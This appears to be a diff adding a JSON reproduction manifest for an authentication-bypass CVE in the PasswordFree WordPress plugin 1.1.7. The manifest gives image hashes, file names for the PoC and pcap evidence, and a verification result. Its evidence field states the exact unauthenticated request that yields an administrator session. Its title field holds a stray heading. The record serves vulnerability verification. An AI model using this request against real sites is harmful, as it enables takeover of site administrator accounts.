@@ -1,0 +1,28 @@
+{
+  "schema": 1,
+  "software": "PasswordFree WordPress plugin",
+  "version": "1.1.7",
+  "image": {
+    "tag": "wordpress-passwordfree:1.1.7",
+    "digest": "sha256:f4c61e6ccfcfe94b634a5a833f7d6dcf2c2bc065b748a64aa323296753ef2bc1",
+    "role": "repro",
+    "tar_sha256": "bfcfd519f7b95a765f049f89f080298d323d69b7a3d35ca935c3ead235223d9b",
+    "tar_bytes": 873564160
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-86704",
+      "title": "1. 结论",
+      "verdict": "PASS",
+      "evidence": "unauth GET /wp-json/wp-no-pass/api/user/auth?userId=1 (no code) -> HTTP 301 + wordpress_logged_in_* cookie; session reaches /wp-admin/profile.php (200), users/1?context=edit (administrator, admin@example.test), admin-ajax rest-nonce and publishes post id=8 echoing the run nonce; controls rejected (bogus code, unknown userId, unauthenticated users/1, fixed 1.1.8)",
+      "poc": "poc/cve-2026-86704.py",
+      "report": "REPORT-CVE-2026-86704.md",
+      "verified_on": "sha256:f4c61e6ccfcfe94b634a5a833f7d6dcf2c2bc065b748a64aa323296753ef2bc1",
+      "verified_at": "2026-12-22T19:40:04Z",
+      "nonce": "RV-68bd6e88edb59fef97b6f05d",
+      "pcap": "evidence/CVE-2026-86704.pcap",
+      "pcap_sha256": "68fa5e94933801f2a7958bfcb419ad71b95650dcf831c77964d755ec7cbde453",
+      "pcap_packets": 190
+    }
+  ]
+}
